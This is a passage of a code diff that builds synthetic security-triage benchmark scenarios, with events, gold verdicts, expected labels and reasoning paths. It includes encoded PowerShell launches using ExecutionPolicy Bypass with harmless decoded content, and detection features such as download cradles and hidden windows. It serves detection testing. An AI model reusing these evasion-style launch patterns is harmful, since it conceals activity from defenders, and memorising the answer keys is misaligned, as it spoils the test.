+        {"claim": "the resulting session is privileged", "refs": [f"{ds}:14"], "check": "SubjectLogonId == TargetLogonId 0x3E7A12"}],
+    "evidence_against": [
+        {"claim": "no post-logon activity is observed, so the compromise is probable, not confirmed", "refs": [f"{ds}:13", f"{ds}:14"]},
+        {"claim": "the owner may have logged on from the same address (e.g. shared NAT) after a misconfigured client failed 12 times",
+         "refs": [f"{ds}:13"]}],
+    "telemetry_gaps": ["no process-creation telemetry for srv07 after 02:13:40", "no TerminalServices session events (21/24/25)",
+                       "no firewall/VPN/NAT records identifying who uses 203.0.113.88", "no confirmation from the account owner"],
+    "what_would_change": [
+        "post-logon indicator on a process of logon session 0x3E7A12 -> compromise confirmed",
+        "owner confirms the logon from a known address -> the success is explained; P1 attempted remains -> malicious, attempted, medium (D-2)",
+        "fewer than 10 de-duplicated failures in 10 min -> brute_force U only -> insufficient_evidence",
+        "an approved penetration test FULLY covering srv07, this source, account and window -> explained -> not malicious"],
+    "alternative_outcomes": {"malicious": "selected", "conflicting": "not reachable: no context record",
+                             "insufficient_evidence": "only if G1 receives no supported brute_force_authentication label",
+                             "benign": "not reachable: unexplained supported suspicious behaviour"},
+    "label_sensitivity": {"verdict_c4_vs_c1": "SENSITIVE", "reachable_verdicts": ["malicious", "insufficient_evidence"],
+                          "d0_labels": {"G1": ["brute_force_authentication"], "G2": ["unknown_behaviour"], "G3": ["unknown_behaviour"]},
+                          "d0_verdict": "malicious", "d0_equals_gold": True, "c4_can_beat_d0": False},
+    "changes_from_v3": ["dataset renamed (v4); events unchanged in content",
+                        "gold re-derived under AGG-2.2 / COMP-1.2 / TRIAGE-2.2: unchanged (P1S -> malicious, probable, critical)"],
+    "events": evs})
+
+# 2 ---------------------------------------------------------------------------------------- approved ConfigMgr Run Scripts (benign)
+ds = "v4draft02_configmgr_approved"
+script2 = "Get-CimInstance Win32_Product | Select-Object Name,Version"
+cmd2 = "powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand " + b64ps(script2)
+H2 = sha(script2)
+NAME2 = "Inventory-InstalledProducts"
+ATT2 = "CHG-2291/ATT-1"
+DERIVED2 = "aegis_derived: SHA-256 (UTF-8) computed by AEGIS over script_text of this record; NOT a ConfigMgr field"
+EXPORT2 = ("assumed: the change requester exported the script text from the ConfigMgr console and attached it to the change; the "
+           f"cited page does not document that approvers can view or export script text ({CM_SCRIPTS})")
+NAME_LABEL2 = (f"documented: script name entered when the script is created; multiple scripts may have the same name ({CM_SCRIPTS}). "
+               "Used as a label only, never as an identity")
+evs = [
+    ev(ds, 1, "2026-03-15T16:20:00Z", provider="ITSM", category="change_record",
+       metadata={"change_id": "CHG-2291", "status": "approved", "window_start": "2026-03-16T08:00:00Z", "window_end": "2026-03-16T12:00:00Z",
+                 "scope_hosts": ["adm05"], "scope_principals": ["NT AUTHORITY\\SYSTEM"], "mechanism": "ConfigMgr Run Scripts",
+                 "mechanism_images": ["ccmexec.exe"],
+                 "approved_actions": [{"action_type": "script_execution", "configmgr_script_name": NAME2, "approved_content_ref": ATT2,
+                                       "content_sha256_derived": H2, "approved_destinations": [], "approved_paths": []}],
+                 "description": "ConfigMgr software inventory run",
+                 "field_provenance": prov(change_id=ITSM, status=ITSM, window_start=ITSM, window_end=ITSM, scope_hosts=ITSM,
+                                          scope_principals=f"documented: Run Scripts executes as the system or computer account ({CM_SCRIPTS})",
+                                          mechanism=ITSM,
+                                          mechanism_images="assumed: CcmExec.exe as the parent of the script host is not documented (assumption A2)",
+                                          approved_actions=(ITSM + "; approved_content_ref is an ITSM attachment reference (the only link to the "
+                                                            "approved text); configmgr_script_name is a label only (duplicate names are "
+                                                            "permitted); content_sha256_derived is aegis_derived, copied from the "
+                                                            "attachment's derived hash"),
+                                          description=ITSM)}),
+    ev(ds, 2, "2026-03-15T15:02:00Z", provider="ConfigMgr console (Software Library > Scripts)", category="configmgr_script_approval",
+       metadata={"script_name": NAME2, "approval_state": "Approved", "author": "CORP\\jdoe", "approver": "CORP\\asmith",
+                 "field_provenance": prov(script_name=NAME_LABEL2,
+                                          approval_state=f"documented: Approval State column; approval by the script approver role ({CM_SCRIPTS})",
+                                          author=f"documented: script author; by default authors cannot approve their own scripts ({CM_SCRIPTS})",
+                                          approver=f"documented: script approver role ({CM_SCRIPTS})")}),
+    ev(ds, 3, "2026-03-16T09:14:01Z", hostname="adm05", provider="ConfigMgr client Scripts.log", category="agent_activity_log",
+       metadata={"activity": "script run recorded",
+                 "field_provenance": prov(activity=("assumed: paraphrase of free-text log content. Scripts.log is documented to record "
+                                                    "'the activity of when Configuration Manager scripts run on the client' "
+                                                    f"({CM_LOGS}); no native fields (e.g. a script identifier or hash) are asserted"))}),
+    ev(ds, 4, "2026-03-16T09:14:03Z", event_id=1, hostname="adm05", username="NT AUTHORITY\\SYSTEM", process_name=PS, process_id=7120,
+       parent_process=CCM, parent_process_id=2304, command_line=cmd2, provider="Microsoft-Windows-Sysmon",
+       channel="Microsoft-Windows-Sysmon/Operational", category="process_creation",
+       metadata={"EventRecordID": 551201, "ProcessGuid": "{8d2f0b1a-1c43-65f5-a1b2-000000001c00}",
+                 "ParentProcessGuid": "{8d2f0b1a-0f10-65f5-0e00-000000001c00}", "IntegrityLevel": "System"}),
+    ev(ds, 5, "2026-03-16T09:14:05Z", event_id=3, hostname="adm05", username="NT AUTHORITY\\SYSTEM", process_name=CCM, process_id=2304,
+       source_ip="10.20.4.15", dest_ip="10.20.0.5", dest_port=443, provider="Microsoft-Windows-Sysmon",
+       channel="Microsoft-Windows-Sysmon/Operational", category="network_connection",
+       metadata={"EventRecordID": 551202, "ProcessGuid": "{8d2f0b1a-0f10-65f5-0e00-000000001c00}", "dest_hostname": "sccm01.corp.example"}),
+    ev(ds, 6, "2026-03-16T09:15:10Z", hostname="adm05", provider="ConfigMgr console (Monitoring > Script Status)", category="configmgr_script_status",
+       metadata={"client_operation_id": 16777321, "device": "adm05", "script_name": NAME2, "exit_code": 0,
+                 "output_format": "JSON",
+                 "field_provenance": prov(client_operation_id=f"documented: ClientOperationId column, an integer value ({CM_SCRIPTS})",
+                                          device="assumed: target device as shown in Script Status; column name not verified",
+                                          script_name=("assumed: script name as shown in Script Status; column name not verified; a "
+                                                       "label only (duplicate names are permitted)"),
+                                          exit_code=f"documented: script exit code, 0 generally indicates success ({CM_SCRIPTS})",
+                                          output_format=f"documented: JSON output via ConvertTo-Json ({CM_SCRIPTS})")}),
+    ev(ds, 7, "2026-03-15T16:20:00Z", provider="ITSM attachment", category="approved_script_content",
+       metadata={"attachment_id": ATT2, "attached_to_change": "CHG-2291", "configmgr_script_name": NAME2, "script_text": script2,
+                 "script_text_sha256_derived": H2,
+                 "field_provenance": prov(attachment_id=ITSM, attached_to_change=ITSM,
+                                          configmgr_script_name="assumed: name as labelled by the exporter; a label only, never an identity",
+                                          script_text=EXPORT2, script_text_sha256_derived=DERIVED2)}),
+]
+U = by_uid(evs)
+f2 = command_features(cmd2)
+assert f2.encoded_command and f2.exec_policy_bypass and f2.no_profile and not f2.download_cradle and not f2.hidden_window
+assert decode_encoded_command(cmd2) == script2 and concealment(f2) == ["encoded_command"]
+assert sha(runtime_content(U[f"{ds}:4"])) == U[f"{ds}:7"]["metadata"]["script_text_sha256_derived"] == H2
+rf2 = red_flags(evs)
+assert not rf2, "ExecutionPolicy Bypass / NoProfile must not produce a red flag"
+cov2, dims2 = change_applicability(U[f"{ds}:1"], U[f"{ds}:4"], approvals=[U[f"{ds}:2"]], statuses=[U[f"{ds}:6"]], contents=[U[f"{ds}:7"]])
+assert cov2 == "FULL" and dims2["action"] == "match" and dims2["independent_telemetry"] == "match", (cov2, dims2)
+assert dims2["product_approval_corroborating"] == "name_consistent_not_exact" and dims2["same_name_approval_records"] == 1, dims2
+assert dims2["operation_record_corroborating"] == "recorded_name_only_not_linkable", dims2
+assert not any(is_public(e["dest_ip"]) for e in evs if e.get("dest_ip"))
+S.append({
+    "draft_id": ds, "title": "Approved ConfigMgr Run Scripts inventory script (encoded PowerShell with ExecutionPolicy Bypass under CcmExec)",
+    "gold": {"verdict": "benign", "compromise_assessment": "none_observed", "triage_priority": "low"},
+    "gold_conditionality": ("benign rests on FULL coverage, whose exact action link uses runtime content visible only under scenario "
+                            "assumption A1 (and mechanism under A2). If A1 is false the executed content is not observable, the action "
+                            "dimension is not_observable, coverage is PARTIAL and the verdict is not benign (see what_would_change)."),
+    "telemetry_groups": [
+        {"group": "G1", "event_uids": [f"{ds}:4"], "behaviour_instance": "process start of PowerShell (ProcessGuid ...1c00)",
+         "summary": "CcmExec -> powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand (decodes to Get-CimInstance Win32_Product)",
+         "expected_labels": ["obfuscated_command"],
+         "acceptable_labels": ["obfuscated_command", "command_interpreter_execution", "sanctioned_admin_activity"],
+         "incorrect_labels_note": "ingress_tool_transfer / credential_dumping are unsupported"},
+        {"group": "G2", "event_uids": [f"{ds}:5"], "behaviour_instance": "CcmExec's own network flow to the internal site server",
+         "summary": "CcmExec -> internal site server 10.20.0.5:443", "expected_labels": ["sanctioned_admin_activity"],
+         "acceptable_labels": ["sanctioned_admin_activity", "trusted_signed_software", "normal_user_activity", "unknown_behaviour"]}],
+    "context_records": [
+        {"record": "X1", "event_uids": [f"{ds}:1"], "kind": "change_record",
+         "facts": "approved change; SYSTEM; ccmexec.exe; approved action references attachment CHG-2291/ATT-1 and its derived hash"},
+        {"record": "X2", "event_uids": [f"{ds}:2"], "kind": "configmgr_script_approval",
+         "facts": "a script NAMED Inventory-InstalledProducts is Approved by a non-author; no content identity"},
+        {"record": "X3", "event_uids": [f"{ds}:3"], "kind": "agent_activity_log", "facts": "Scripts.log records a script run on adm05 (no native fields asserted)"},
+        {"record": "X4", "event_uids": [f"{ds}:6"], "kind": "configmgr_script_status",
+         "facts": "ClientOperationId 16777321, exit code 0; device and name columns assumed; not linkable to the process or content"},
+        {"record": "X5", "event_uids": [f"{ds}:7"], "kind": "approved_script_content",
+         "facts": "the approved script text attached to CHG-2291 (export mechanism assumed) with its AEGIS-derived SHA-256"}],
+    "context_applicability": [{"record": "X1", "applies_to": f"{ds}:4", "result": cov2, "dimensions": dims2,
+                               "note": ("exact action identity = AEGIS-derived hash of the runtime-visible executed content (decoded "
+                                        "-EncodedCommand, assumption A1) equals the AEGIS-derived hash of the attachment reached through "
+                                        "the change record's attachment reference. ConfigMgr approval and status records corroborate by "
+                                        "name only and are never used as identity")}],
+    "evidence_linkage": {
+        "configmgr_approval_metadata": {"record": "X2", "establishes": "a script with this name is Approved by a non-author approver",
+                                        "cannot_establish": "which script content was approved: names are not unique and no script identifier or hash is documented"},
+        "operation_status": {"record": "X4", "establishes": "a ClientOperationId (integer) and exit code 0 for a script run",
+                             "cannot_establish": "a link to process 7120 or to the executed content (device/name columns assumed; names not unique)"},
+        "scripts_log_activity": {"record": "X3", "establishes": "the ConfigMgr client recorded script activity on adm05",
+                                 "cannot_establish": "anything field-level: the log format is undocumented"},
+        "approved_content_export": {"record": "X5", "establishes": "the exact text approved under CHG-2291",
+                                    "limitation": "export mechanism is an assumption; it cannot be tied to the ConfigMgr approval except by name"},
+        "aegis_derived_hashes": {"approved": H2, "executed": sha(runtime_content(U[f"{ds}:4"])),
+                                 "method": "SHA-256 over UTF-8 text, computed by AEGIS; neither is a ConfigMgr field"},
+        "runtime_content_evidence": {"event": f"{ds}:4", "source": "Sysmon 1 command line, decoded -EncodedCommand",
+                                     "depends_on": "assumption A1 (launch form carries the script text)"},
+        "exact_link": "executed-content hash == approved-attachment hash, reached by approved_content_ref (no name used)",
+        "gap_if_A1_fails": ("if the client runs the script from a file whose text is not logged, the executed content is not "
+                            "observable: action not_observable -> PARTIAL -> no V3a. A PowerShell 4104 script-block record of the "
+                            "executed text would restore the exact link (decision R-9: use it in held-out ConfigMgr scenarios)")},
+    "source_validation": {
+        "documented": ["Scripts.log records when ConfigMgr scripts run on the client", "Run Scripts executes as the system or computer account",
+                       "scripts need approval by the script approver role; authors cannot approve their own scripts by default",
+                       "Approval State column", "ClientOperationId column (integer)", "exit code 0 generally indicates success",
+                       "JSON output", "multiple scripts may have the same name"],
+        "not_documented_and_not_asserted": ["any script identifier, GUID, hash or version (in Scripts.log or elsewhere on the cited pages)",
+                                            "Scripts.log line format", "that approvers can view or export the script text",
+                                            "a link from ClientOperationId to a process or to script content",
+                                            "how the client launches PowerShell (command-line form, -EncodedCommand vs a script file)",
+                                            "CcmExec.exe as the parent process of the script host"],
+        "scenario_assumptions": {"A1": "the process command line carries the script as -EncodedCommand, so the executed text is visible",
+                                 "A2": "the process parent is CcmExec.exe",
+                                 "A3": "the requester's export attached to the change is the text submitted in ConfigMgr (only a name links them)"},
+        "sources": [CM_SCRIPTS, CM_LOGS]},
+    "provenance": {"process_identities": {f"{ds}:4": process_identity(U[f"{ds}:4"], evs), f"{ds}:5": process_identity(U[f"{ds}:5"], evs)}},
+    "expected_indicators": [{"id": "U-obfuscated_command", "tier": "U", "refs": [f"{ds}:4"],
+                             "explained_by": ("X1 FULL: content-linked to the approved attachment X5; behaviour consistent with the exact "
+                                              "approved script (case 2 of the conflict definition)")}],
+    "expected_red_flags": rf_view(rf2),
+    "contextual_features_not_red_flags": {f"{ds}:4": ["exec_policy_bypass", "no_profile"]},
+    "activity_states": {"download_requested": False, "execution_observed_of_approved_script": True},
+    "aggregation_path": ("AGG-2.2: the supported U (obfuscated_command) is on a FULL-covered root whose executed content equals the approved "
+                         "content; no uncovered red flag -> explained; no M; no unexplained indicator; no gap -> V3a benign (covered)."),
+    "compromise_path": "COMP-1.2: V3 -> none_observed.",
+    "triage_path": "TRIAGE-2.2 T4 low.",
+    "evidence_for": [
+        {"claim": "the executed script text is the text approved under the change", "refs": [f"{ds}:1", f"{ds}:7", f"{ds}:4"],
+         "check": "AEGIS-derived hashes equal; attachment reached by reference, not by name"},
+        {"claim": "a script with that name was approved in ConfigMgr by a non-author approver (corroborating, name-level only)",
+         "refs": [f"{ds}:2"], "check": "Approved; approver != author; 1 record with that name"},
+        {"claim": "ConfigMgr recorded script activity on adm05 and an operation with exit code 0 (corroborating, not linkable)",
+         "refs": [f"{ds}:3", f"{ds}:6"], "check": "Scripts.log activity; ClientOperationId integer"},
+        {"claim": "host, time, principal and mechanism within the declared scope; telemetry from a different provider agrees",
+         "refs": [f"{ds}:1", f"{ds}:4"], "check": "all required dimensions match"}],
+    "evidence_against": [
+        {"claim": "encoded PowerShell with ExecutionPolicy Bypass is common in attacks; benign here only because the exact action is approved",
+         "refs": [f"{ds}:4"]},
+        {"claim": "the ConfigMgr approval cannot be tied to the approved text except by name; a same-name script could have been approved instead",
+         "refs": [f"{ds}:2", f"{ds}:7"]},
+        {"claim": "the exact link depends on assumption A1 (launch form), which is not documented", "refs": [f"{ds}:4"]}],
+    "telemetry_gaps": ["PowerShell script-block logging (4104) of the executed text", "ConfigMgr audit of who created/approved the script and when",
+                       "the actual Run Scripts launch command line on a real client (not documented; assumption A1)",
+                       "any documented script identifier linking the ConfigMgr approval to content"],
+    "what_would_change": [
+        "executed content not visible (script launched from a file, no 4104) -> action not_observable -> PARTIAL -> V3a unavailable -> "
+        "insufficient_evidence unless the V3b observed-complete conditions hold (they need a telemetry inventory, absent here)",
+        "executed-content hash differs from the approved attachment -> CONTRADICTED -> RF7 + unexplained U on one root -> insufficient_evidence, high",
+        "approval found only by script name (no attachment reference) -> exact link unavailable -> DEFECTIVE -> not benign",
+        "no ConfigMgr record of that name Approved by a non-author -> corroboration contradicts -> CONTRADICTED",
+        "a second, Denied script with the same name -> no change (name-level corroboration is never exact; the content link decides)",
+        "an additional child process or write not consistent with the approved script, with M established on it -> conflicting"],
+    "alternative_outcomes": {"benign": "selected (conditional on A1/A2)", "insufficient_evidence": "if any required dimension were undeclared, not observable or mismatched",
+                             "conflicting": "not reachable: no harmful activity outside the approved scope", "malicious": "not reachable"},
+    "label_sensitivity": {"verdict_c4_vs_c1": "INVARIANT", "reachable_verdicts": ["benign"],
+                          "reason": "every supportable malicious-indicative label falls on the FULL-covered root and is consistent with the approval",
+                          "d0_labels": {"G1": ["obfuscated_command", "command_interpreter_execution", "sanctioned_admin_activity"], "G2": ["unknown_behaviour"]},
+                          "d0_verdict": "benign", "d0_equals_gold": True, "c4_can_beat_d0": False},
+    "changes_from_v3": [
+        "v3 linked the ConfigMgr approval to the action by script NAME and gave the approval record a content hash; duplicate script names "
+        "are permitted and ConfigMgr documents no script identifier/hash, so the approval record now carries no hash and is corroborating only",
+        "new record X5: the approved script text exported and attached to the change (export mechanism declared as an assumption); its hash is AEGIS-derived",
+        "exact action identity now = executed-content hash (runtime evidence, assumption A1) == attachment hash reached by attachment reference",
+        "status record (ClientOperationId) is recorded as not linkable to the process or content",
+        "R-7: the agreeing telemetry must come from a different provider than the context record (dimension independent_telemetry)",
+        "gold unchanged (benign / none_observed / low) but now explicitly conditional on assumptions A1 and A2"],
+    "events": evs})
+
+# 3 ---------------------------------------------------------------------------------------- truncated encoded PowerShell
+ds = "v4draft03_ps_insufficient"
+full = b64ps("$s='" + "A" * 60 + "'; Write-Output $s")
+cmd3 = "powershell.exe -NoProfile -EncodedCommand " + full[:57]
+AEG = "synthetic_schema: AEGIS collector telemetry-gap record"
+evs = [
+    ev(ds, 1, "2026-03-18T15:42:10Z", event_id=4688, hostname="ws31", username="CORP\\mlee", process_name=PS, process_id=9012,
+       parent_process=r"C:\Windows\explorer.exe", parent_process_id=4410, command_line=cmd3,
+       provider="Microsoft-Windows-Security-Auditing", channel="Security", category="process_creation",
+       metadata={"EventRecordID": 3310457, "CommandLineTruncated": True, "SubjectLogonId": "0x51A2C"}),
+    ev(ds, 2, "2026-03-18T15:42:10Z", hostname="ws31", provider="AEGIS-collector", category="telemetry_gap",
+       metadata={"missing": ["network", "file", "sysmon", "powershell_scriptblock"], "gap_start": "2026-03-18T00:00:00Z",
+                 "gap_end": "2026-03-19T00:00:00Z", "note": "legacy build; only Security 4688 is collected",
+                 "field_provenance": prov(missing=AEG, gap_start=AEG, gap_end=AEG, note=AEG)}),
+]
+f3 = command_features(cmd3)
+prefix3 = partial_decode_prefix(cmd3)
+assert f3.encoded_command and decode_encoded_command(cmd3) is None and not f3.hidden_window and not f3.download_cradle
+assert len(full[:57]) % 4 == 1 and prefix3 == "$s='" + "A" * 17, prefix3
+rf3 = red_flags(evs)
+assert not rf3
+S.append({
+    "draft_id": ds, "title": "User-launched encoded PowerShell with a truncated, partially decodable payload and no other telemetry",
+    "gold": {"verdict": "insufficient_evidence", "compromise_assessment": "undetermined", "triage_priority": "high"},
+    "telemetry_groups": [
+        {"group": "G1", "event_uids": [f"{ds}:1"], "behaviour_instance": "process start (4688; identity host+PID+start+image)",
+         "summary": "explorer.exe -> powershell -NoProfile -EncodedCommand <truncated; 56-char prefix decodes to $s='AAAA...>",
+         "expected_labels": ["obfuscated_command"], "acceptable_labels": ["obfuscated_command", "command_interpreter_execution", "insufficient_information"],
+         "incorrect_labels_note": "ingress_tool_transfer and normal_user_activity are unsupported"}],
+    "context_records": [{"record": "X1", "event_uids": [f"{ds}:2"], "kind": "telemetry_gap", "facts": "no network, file, Sysmon or script-block telemetry for ws31 that day"}],
+    "context_applicability": [],
+    "decoding": {"payload_chars": 57, "valid_base64_prefix_chars": 56, "prefix_decoded": prefix3, "status": "PARTIALLY DECODABLE, UNINFORMATIVE PREFIX"},
+    "provenance": {"process_identities": {f"{ds}:1": process_identity(evs[0], evs)}},
+    "expected_indicators": [{"id": "U-obfuscated_command", "tier": "U", "refs": [f"{ds}:1"], "explained_by": None}],
+    "expected_red_flags": rf_view(rf3),
+    "activity_states": {"command_fully_decodable": False},
+    "aggregation_path": "AGG-2.2: one unexplained U; no independent indicator; telemetry gap -> not benign (V3b needs complete telemetry) -> V4.",
+    "compromise_path": "COMP-1.2: V4 -> undetermined.",
+    "triage_path": "TRIAGE-2.2 T2 high: unexplained U with visibility limitations (partially decodable command; telemetry gap).",
+    "evidence_for": [
+        {"claim": "an interactive user launched encoded PowerShell", "refs": [f"{ds}:1"], "check": "parent explorer.exe, -EncodedCommand"},
+        {"claim": "only an uninformative prefix of the content decodes", "refs": [f"{ds}:1"], "check": "57 chars = 1 mod 4; prefix $s='AAAA..."},
+        {"claim": "follow-on activity can be neither confirmed nor refuted", "refs": [f"{ds}:2"], "check": "telemetry gap covers the day"}],
+    "evidence_against": [
+        {"claim": "escalating encoded user PowerShell is a triage decision (high here), not proof of malice", "refs": [f"{ds}:1"]},
+        {"claim": "the readable prefix is benign-looking, which is weak evidence either way", "refs": [f"{ds}:1"]}],
+    "telemetry_gaps": ["full command line", "PowerShell script-block logging (4104)", "network and file telemetry", "user interview / ticket"],
+    "what_would_change": [
+        "full decode with a download+execute cradle plus an independent indicator -> malicious",
+        "complete telemetry and a fully decodable harmless command with no supported suspicious label -> V3b benign (D-6); with the "
+        "obfuscated_command label supported, the U stays unexplained -> insufficient_evidence",
+        "a FULL-covering approval of this exact command -> explained -> benign"],
+    "alternative_outcomes": {"insufficient_evidence": "selected", "malicious": "no independent indicator",
+                             "benign": "telemetry incomplete and an unexplained supported U", "conflicting": "not reachable"},
+    "label_sensitivity": {"verdict_c4_vs_c1": "INVARIANT", "reachable_verdicts": ["insufficient_evidence"],
+                          "reason": "telemetry gap blocks benign under every label assignment; one root cannot establish M",
+                          "d0_labels": {"G1": ["obfuscated_command", "command_interpreter_execution"]}, "d0_verdict": "insufficient_evidence",
+                          "d0_equals_gold": True, "c4_can_beat_d0": False},
+    "changes_from_v3": ["dataset renamed (v4); events unchanged in content",
+                        "gold re-derived under AGG-2.2 / COMP-1.2 / TRIAGE-2.2 (R-8: the gap is a relevant visibility gap): unchanged"],
+    "events": evs})
+
+# 4 ---------------------------------------------------------------------------------------- signed backup agent vs TI
+ds = "v4draft04_backup_agent_ti"
+agent = r"C:\Program Files\BackupVendor\bvagent.exe"
+TIS = "synthetic_schema: AEGIS TI-match schema"
+VEN = "synthetic_schema: AEGIS vendor endpoint-list record"
+evs = [
+    ev(ds, 1, "2026-03-19T18:00:00Z", provider="ITSM", category="change_record",
+       metadata={"change_id": "CHG-2310", "status": "approved", "window_start": "2026-03-20T00:00:00Z", "window_end": "2026-03-20T04:00:00Z",
+                 "scope_hosts": ["srv12"], "scope_principals": ["NT AUTHORITY\\SYSTEM"], "mechanism": "vendor installer",
+                 "mechanism_images": ["bvsetup.exe"], "publisher": "BackupVendor Ltd",
+                 "approved_actions": [{"action_type": "package_install", "package": "BackupVendor Agent", "from_version": "9.3",
+                                       "to_version": "9.4.0.112", "installer_image": "bvsetup.exe"}],
+                 "description": "Backup agent upgrade 9.3 -> 9.4",
+                 "field_provenance": prov(change_id=ITSM, status=ITSM, window_start=ITSM, window_end=ITSM, scope_hosts=ITSM,
+                                          scope_principals=ITSM, mechanism=ITSM, mechanism_images=ITSM, publisher=ITSM,
+                                          approved_actions=ITSM, description=ITSM)}),
+    ev(ds, 2, "2026-03-20T01:05:12Z", event_id=1, hostname="srv12", username="NT AUTHORITY\\SYSTEM", process_name=agent, process_id=3320,
+       parent_process=r"C:\Windows\System32\services.exe", parent_process_id=712, command_line=f'"{agent}" --sync --profile nightly',
+       provider="Microsoft-Windows-Sysmon", channel="Microsoft-Windows-Sysmon/Operational", category="process_creation",
+       metadata={"EventRecordID": 772031, "ProcessGuid": "{5a0e9c21-4b2f-65fa-3c01-000000002a00}", "Signed": True,
+                 "SignatureStatus": "Valid", "Publisher": "BackupVendor Ltd", "FileVersion": "9.4.0.112"}),
+    ev(ds, 3, "2026-03-20T01:05:20Z", event_id=3, hostname="srv12", username="NT AUTHORITY\\SYSTEM", process_name=agent, process_id=3320,
+       source_ip="10.40.1.12", dest_ip="198.51.100.200", dest_port=8443, provider="Microsoft-Windows-Sysmon",
+       channel="Microsoft-Windows-Sysmon/Operational", category="network_connection",
+       metadata={"EventRecordID": 772032, "ProcessGuid": "{5a0e9c21-4b2f-65fa-3c01-000000002a00}"}),
+    ev(ds, 4, "2026-03-20T01:06:00Z", provider="ThreatIntel", category="threat_intel_match", dest_ip="198.51.100.200",
+       metadata={"feed": "community-c2-list", "indicator": "198.51.100.200", "indicator_type": "ipv4", "match_type": "exact",
+                 "matched_on": "observed_connection", "matched_event": f"{ds}:3", "first_seen": "2026-03-02", "last_seen": "2026-03-18",
+                 "confidence": "medium", "source_reliability": "community_unverified", "threat_tags": ["suspected_c2"],
+                 "shared_infrastructure": None, "sightings": 3,
+                 "field_provenance": {k: TIS for k in ("feed", "indicator", "indicator_type", "match_type", "matched_on", "matched_event",
+                                                       "first_seen", "last_seen", "confidence", "source_reliability", "threat_tags",
+                                                       "shared_infrastructure", "sightings")}}),
+    ev(ds, 5, "2026-03-01T00:00:00Z", provider="VendorDocs", category="endpoint_reference",
+       metadata={"publisher": "BackupVendor Ltd", "process": "bvagent.exe", "list_version": "2026-03-01", "covers_versions": ["9.3"],
+                 "endpoints": ["203.0.113.40", "203.0.113.41"], "source": "vendor_official",
+                 "retrieved_at": "2026-03-05T10:00:00Z", "document_sha256": sha("BackupVendor endpoint list 2026-03-01"),
+                 "field_provenance": dict({k: VEN for k in ("publisher", "process", "list_version", "covers_versions", "endpoints", "source",
+                                                            "retrieved_at")},
+                                          document_sha256="aegis_derived: SHA-256 of the retrieved vendor document, computed by AEGIS at retrieval")}),
+]
+U = by_uid(evs)
+f4 = command_features(evs[1]["command_line"])
+assert not f4.encoded_command and not f4.download_cradle and not f4.hidden_window
+cov4, dims4 = change_applicability(U[f"{ds}:1"], U[f"{ds}:2"])
+assert cov4 == "UNRELATED" and dims4["mechanism"] == "mismatch", (cov4, dims4)
+el4, eldims4 = endpoint_list_applicability(U[f"{ds}:5"], U[f"{ds}:3"], U[f"{ds}:2"])
+assert el4 == "NOT_COVERING" and eldims4["authentic"] == "match" and eldims4["version_current"] == "mismatch", (el4, eldims4)
+rf4 = red_flags(evs, applicable_lists=[(U[f"{ds}:5"], el4)])
+assert rf4 == {}, rf4
+tier4, age4, grade4 = ti_tier(U[f"{ds}:4"], U[f"{ds}:3"])
+assert tier4 == "medium" and grade4 == "unverified" and 2.0 <= age4 < 2.1, (tier4, age4, grade4)
+S.append({
+    "draft_id": ds, "title": "Signed backup agent (just upgraded to 9.4) connects to an IP a community feed lists as suspected C2",
+    "gold": {"verdict": "insufficient_evidence", "compromise_assessment": "undetermined", "triage_priority": "high"},
+    "telemetry_groups": [
+        {"group": "G1", "event_uids": [f"{ds}:2"], "behaviour_instance": "process start of bvagent.exe 9.4",
+         "summary": "validly signed bvagent.exe 9.4 started by services.exe with --sync --profile nightly",
+         "expected_labels": ["trusted_signed_software"], "acceptable_labels": ["trusted_signed_software", "sanctioned_admin_activity", "unknown_behaviour"]},
+        {"group": "G2", "event_uids": [f"{ds}:3"], "behaviour_instance": "network flow of that process instance",
+         "summary": "bvagent.exe -> 198.51.100.200:8443 (public)", "expected_labels": ["unknown_behaviour"],
+         "acceptable_labels": ["unknown_behaviour", "insufficient_information", "trusted_signed_software"],
+         "acceptable_labels_c3_c4": ["unknown_behaviour", "insufficient_information", "trusted_signed_software", "known_malicious_indicator"],
+         "incorrect_labels_note": "ingress_tool_transfer is unsupported; known_malicious_indicator carries no weight (D-11)"}],
+    "context_records": [
+        {"record": "X1", "event_uids": [f"{ds}:1"], "kind": "change_record", "facts": "approved change covers INSTALLING 9.4 via bvsetup.exe"},
+        {"record": "X2", "event_uids": [f"{ds}:4"], "kind": "threat_intel_match",
+         "facts": "TI tier MEDIUM, grade UNVERIFIED (exact, 2.05 days, medium confidence, community_unverified source, sharing unknown)"},
+        {"record": "X3", "event_uids": [f"{ds}:5"], "kind": "endpoint_reference", "facts": "authentic vendor list, but covers 9.3 only -> NOT_COVERING (D-5)"}],
+    "context_applicability": [
+        {"record": "X1", "applies_to": f"{ds}:2", "result": cov4, "dimensions": dims4, "note": "the upgrade does not cover the agent's nightly sync"},
+        {"record": "X3", "applies_to": f"{ds}:3", "result": el4, "dimensions": eldims4,
+         "note": "authentic and recent but not current for the observed version: neither mitigation of the TI match nor RF6"}],
+    "provenance": {"process_provenance_verified": True, "note": "valid signature + services.exe parent = process provenance only"},
+    "expected_indicators": [{"id": "TI-medium-unverified", "tier": "medium TI, unverified grade (non-contributing: never part of M)",
+                             "refs": [f"{ds}:4", f"{ds}:3"], "root": "OBS:198.51.100.200", "label_free": True}],
+    "expected_red_flags": rf_view(rf4),
+    "activity_states": {"connection_observed": True, "transfer_confirmed": False},
+    "aggregation_path": ("AGG-2.2: one unexplained medium-TI match of UNVERIFIED grade (label-free; R-4: community-only TI never contributes "
+                         "to M); no other indicator; no applicable mitigation -> not benign (unexplained indicator) and no M -> V4."),
+    "compromise_path": "COMP-1.2: V4 -> undetermined.",
+    "triage_path": ("TRIAGE-2.2 T2 high: an unexplained indicator (medium TI) with a visibility limitation (reference data not current "
+                    "for the observed version)."),
+    "evidence_for": [
+        {"claim": "a medium-tier but unverified TI listing matches the destination exactly and recently", "refs": [f"{ds}:3", f"{ds}:4"],
+         "check": "tier medium, grade unverified"},
+        {"claim": "no applicable context covers or mitigates the connection", "refs": [f"{ds}:1", f"{ds}:5"], "check": "UNRELATED; NOT_COVERING"},
+        {"claim": "the process is the genuine vendor agent (provenance only)", "refs": [f"{ds}:2"], "check": "signature Valid; parent services.exe"}],
+    "evidence_against": [
+        {"claim": "malicious reading: a compromised 9.4 package would look like this", "refs": [f"{ds}:2", f"{ds}:3"]},
+        {"claim": "benign reading: 9.4 may use a new endpoint and the community listing may be a false positive", "refs": [f"{ds}:4", f"{ds}:5"]}],
